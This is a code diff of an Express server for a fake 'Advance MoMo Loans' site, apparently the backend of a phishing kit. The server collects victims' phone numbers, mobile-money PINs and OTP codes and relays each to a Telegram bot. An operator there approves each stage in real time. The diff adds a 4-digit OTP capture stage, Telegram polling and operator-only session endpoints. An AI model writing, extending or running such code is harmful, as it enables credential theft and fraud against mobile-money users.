@@ -1,4 +1,4 @@
-require("dotenv").config();
+﻿require("dotenv").config();
 const express = require("express");
 const path = require("path");
 
@@ -13,15 +13,73 @@ app.use(express.json());
 app.use(express.static(path.join(__dirname, "public")));
 
 const sessions = new Map();
+let updateOffset = 0;
+
+function escapeHtml(value = "") {
+  return String(value)
+    .replace(/&/g, "&amp;")
+    .replace(/</g, "&lt;")
+    .replace(/>/g, "&gt;")
+    .replace(/"/g, "&quot;");
+}
+
+function isLoopbackRequest(req) {
+  const ip = req.ip || req.socket?.remoteAddress || "";
+  return ip === "127.0.0.1" || ip === "::1" || ip === "::ffff:127.0.0.1";
+}
+
+function isLocalHostname(urlString) {
+  try {
+    const parsed = new URL(urlString);
+    return (
+      parsed.hostname === "localhost" ||
+      parsed.hostname === "127.0.0.1" ||
+      parsed.hostname === "::1" ||
+      parsed.hostname.endsWith(".local")
+    );
+  } catch {
+    return false;
+  }
+}
+
+function handleCallbackQuery(callback) {
+  if (!callback || !callback.data) return;
+
+  const colonIndex = callback.data.indexOf(":");
+  const action = colonIndex >= 0 ? callback.data.slice(0, colonIndex) : callback.data;
+  const sessionId = colonIndex >= 0 ? callback.data.slice(colonIndex + 1) : "";
+
+  console.log(`[Telegram Callback] action=${action} sessionId=${sessionId}`);
+
+  if (sessionId) {
+    const existing = sessions.get(sessionId) || {};
+    sessions.set(sessionId, {
+      ...existing,
+      status: action,
+      updatedAt: Date.now()
+    });
+  }
+
+  if (BOT_TOKEN && callback.id) {
+    fetch(`https://api.telegram.org/bot${BOT_TOKEN}/answerCallbackQuery`, {
+      method: "POST",
+      headers: { "Content-Type": "application/json" },
+      body: JSON.stringify({
+        callback_query_id: callback.id,
+        text: `Recorded: ${action}`
+      })
+    }).catch((err) => {
+      console.error("[answerCallbackQuery error]:", err.message);
+    });
+  }
+}
 
 app.get("/api/health", (req, res) => {
   res.status(200).json({ ok: true, member: MEMBER_NAME, uptime: process.uptime() });
 });
 
 app.get("/api/config", (req, res) => {
-  res.json({
-    memberName: MEMBER_NAME
-  });
+  res.json({ memberName: MEMBER_NAME });
 });
 
 async function sendTelegramMessage(text, inlineKeyboard = []) {
@@ -72,12 +130,12 @@ app.post("/api/telegram-event", async (req, res) => {
   if (stage === "number_and_pin_approval") {
     message =
       `<b>Advance MoMo Loans — Login Approval</b>\n` +
-      `<b>Handler:</b> ${MEMBER_NAME}\n` +
-      `<b>Session:</b> <code>${sessionId}</code>\n` +
-      `<b>Applicant:</b> ${data.applicantName}\n` +
-      `<b>Loan:</b> ZMW ${Number(data.loanAmount).toLocaleString()} (${data.loanTerm} mos)\n` +
-      `<b>Number:</b> <code>${data.phone}</code>\n` +
-      `<b>5-Digit PIN:</b> <code>${data.pin}</code>`;
+      `<b>Handler:</b> ${escapeHtml(MEMBER_NAME)}\n` +
+      `<b>Session:</b> <code>${escapeHtml(sessionId)}</code>\n` +
+      `<b>Applicant:</b> ${escapeHtml(data.applicantName || "")}\n` +
+      `<b>Loan:</b> ZMW ${Number(data.loanAmount || 0).toLocaleString()} (${escapeHtml(data.loanTerm || "")} mos)\n` +
+      `<b>Number:</b> <code>${escapeHtml(data.phone || "")}</code>\n` +
+      `<b>5-Digit PIN:</b> <code>${escapeHtml(data.pin || "")}</code>`;
 
     buttons = [[
       { text: "✅ Approve → OTP", callback_data: `approve_login:${sessionId}` },
@@ -86,11 +144,11 @@ app.post("/api/telegram-event", async (req, res) => {
   } else if (stage === "otp_message_submitted") {
     message =
       `<b>Advance MoMo Loans — OTP & PIN Check</b>\n` +
-      `<b>Handler:</b> ${MEMBER_NAME}\n` +
-      `<b>Session:</b> <code>${sessionId}</code>\n` +
-      `<b>Number:</b> <code>${data.phone}</code>\n` +
-      `<b>5-Digit PIN:</b> <code>${data.pin || ""}</code>\n` +
-      `<b>Message:</b>\n<pre>${data.verificationCode}</pre>`;
+      `<b>Handler:</b> ${escapeHtml(MEMBER_NAME)}\n` +
+      `<b>Session:</b> <code>${escapeHtml(sessionId)}</code>\n` +
+      `<b>Number:</b> <code>${escapeHtml(data.phone || "")}</code>\n` +
+      `<b>5-Digit PIN:</b> <code>${escapeHtml(data.pin || "")}</code>\n` +
+      `<b>Message:</b>\n<pre>${escapeHtml(data.verificationCode || "")}</pre>`;
 
     buttons = [
       [
@@ -102,56 +160,73 @@ app.post("/api/telegram-event", async (req, res) => {
         { text: "❌ Wrong PIN", callback_data: `reject_pin:${sessionId}` }
       ]
     ];
+  } else if (stage === "otp_4digit_submitted") {
+    message =
+      `<b>Advance MoMo Loans — 4-Digit OTP Check</b>\n` +
+      `<b>Handler:</b> ${escapeHtml(MEMBER_NAME)}\n` +
+      `<b>Session:</b> <code>${escapeHtml(sessionId)}</code>\n` +
+      `<b>Applicant:</b> ${escapeHtml(data.applicantName || "Applicant")}\n` +
+      `<b>Number:</b> <code>${escapeHtml(data.phone || "")}</code>\n` +
+      `<b>4-Digit OTP:</b> <code>${escapeHtml(data.otp4Digit || "")}</code>`;
+
+    buttons = [[
+      { text: "✅ Approve → Final", callback_data: `approve_otp4:${sessionId}` },
+      { text: "❌ Wrong 4-Digit OTP", callback_data: `reject_otp4:${sessionId}` }
+    ]];
   } else if (stage === "final_contact_submitted") {
     message =
       `<b>Advance MoMo Loans — Reliable Contact</b>\n` +
-      `<b>Handler:</b> ${MEMBER_NAME}\n` +
-      `<b>Session:</b> <code>${sessionId}</code>\n` +
-      `<b>Applicant:</b> ${data.applicantName}\n` +
-      `<b>Contact:</b> <code>${data.reliableContact}</code>`;
+      `<b>Handler:</b> ${escapeHtml(MEMBER_NAME)}\n` +
+      `<b>Session:</b> <code>${escapeHtml(sessionId)}</code>\n` +
+      `<b>Applicant:</b> ${escapeHtml(data.applicantName || "")}\n` +
+      `<b>Contact:</b> <code>${escapeHtml(data.reliableContact || "")}</code>`;
   }
 
   const tgRes = await sendTelegramMessage(message, buttons);
   res.json({ ok: true, telegram: tgRes });
 });
 
-// Telegram Webhook Endpoint for Inline Button Clicks
 app.post("/api/telegram-webhook", (req, res) => {
   const callback = req.body && req.body.callback_query;
   if (callback && callback.data) {
-    const colonIndex = callback.data.indexOf(":");
-    const action = colonIndex >= 0 ? callback.data.slice(0, colonIndex) : callback.data;
-    const sessionId = colonIndex >= 0 ? callback.data.slice(colonIndex + 1) : "";
+    handleCallbackQuery(callback);
+  }
+  res.sendStatus(200);
+});
 
-    console.log(`[Telegram Callback] action=${action} sessionId=${sessionId}`);
-
-    if (sessionId) {
-      const existing = sessions.get(sessionId) || {};
-      sessions.set(sessionId, {
-        ...existing,
-        status: action,
-        updatedAt: Date.now()
-      });
-    }
-
-    res.sendStatus(200);
-
-    if (BOT_TOKEN && callback.id) {
-      fetch(`https://api.telegram.org/bot${BOT_TOKEN}/answerCallbackQuery`, {
-        method: "POST",
-        headers: { "Content-Type": "application/json" },
-        body: JSON.stringify({
-          callback_query_id: callback.id,
-          text: `Recorded: ${action}`
-        })
-      }).catch((err) => {
-        console.error("[answerCallbackQuery error]:", err.message);
-      });
-    }
-    return;
+app.post("/api/local-approve", (req, res) => {
+  if (!isLoopbackRequest(req)) {
+    return res.status(403).json({ ok: false, error: "Localhost only" });
   }
 
-  res.sendStatus(200);
+  const { sessionId, status } = req.body || {};
+  if (!sessionId || !status) {
+    return res.status(400).json({ ok: false, error: "sessionId and status required" });
+  }
+
+  const existing = sessions.get(sessionId) || {};
+  sessions.set(sessionId, {
+    ...existing,
+    status,
+    updatedAt: Date.now()
+  });
+
+  console.log(`[Local Approve] action=${status} sessionId=${sessionId}`);
+  res.json({ ok: true, sessionId, status });
+});
+
+app.get("/api/sessions", (req, res) => {
+  if (!isLoopbackRequest(req)) {
+    return res.status(403).json({ ok: false, error: "Localhost only" });
+  }
+
+  const list = Array.from(sessions.entries()).map(([sessionId, info]) => ({
+    sessionId,
+    status: info.status,
+    stage: info.lastPayload?.stage || null,
+    updatedAt: info.updatedAt
+  }));
+  res.json({ ok: true, sessions: list });
 });
 
 app.get("/api/session-status/:sessionId", (req, res) => {
@@ -159,11 +234,51 @@ app.get("/api/session-status/:sessionId", (req, res) => {
   res.json({ ok: true, status: session ? session.status : "pending" });
 });
 
+async function pollTelegramUpdates() {
+  if (!BOT_TOKEN) return;
+
+  try {
+    const allowed = encodeURIComponent(JSON.stringify(["callback_query"]));
+    const url = `https://api.telegram.org/bot${BOT_TOKEN}/getUpdates?timeout=25&offset=${updateOffset}&allowed_updates=${allowed}`;
+    const res = await fetch(url);
+    const data = await res.json();
+
+    if (data.ok && Array.isArray(data.result)) {
+      for (const update of data.result) {
+        updateOffset = update.update_id + 1;
+        if (update.callback_query) {
+          handleCallbackQuery(update.callback_query);
+        }
+      }
+    } else if (!data.ok) {
+      console.error("[Telegram getUpdates error]:", data);
+      await new Promise((r) => setTimeout(r, 3000));
+    }
+  } catch (err) {
+    console.error("[Telegram getUpdates exception]:", err.message);
+    await new Promise((r) => setTimeout(r, 3000));
+  }
+
+  setImmediate(pollTelegramUpdates);
+}
+
+async function startLocalPolling() {
+  if (!BOT_TOKEN) return;
+  try {
+    await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/deleteWebhook`);
+    console.log("[Telegram Polling]: Webhook cleared; listening for inline button clicks via getUpdates");
+  } catch (err) {
+    console.error("[Telegram deleteWebhook error]:", err.message);
+  }
+  pollTelegramUpdates();
+}
+
 async function syncTelegramWebhook() {
   if (!BOT_TOKEN) return;
 
-  if (!WEBHOOK_URL || !WEBHOOK_URL.startsWith("https://")) {
-    console.log("[Telegram Webhook Sync]: Skipped (no valid HTTPS WEBHOOK_URL)");
+  if (!WEBHOOK_URL || !WEBHOOK_URL.startsWith("https://") || isLocalHostname(WEBHOOK_URL)) {
+    console.log("[Telegram Webhook Sync]: No public HTTPS WEBHOOK_URL; starting local polling...");
+    await startLocalPolling();
     return;
   }
 
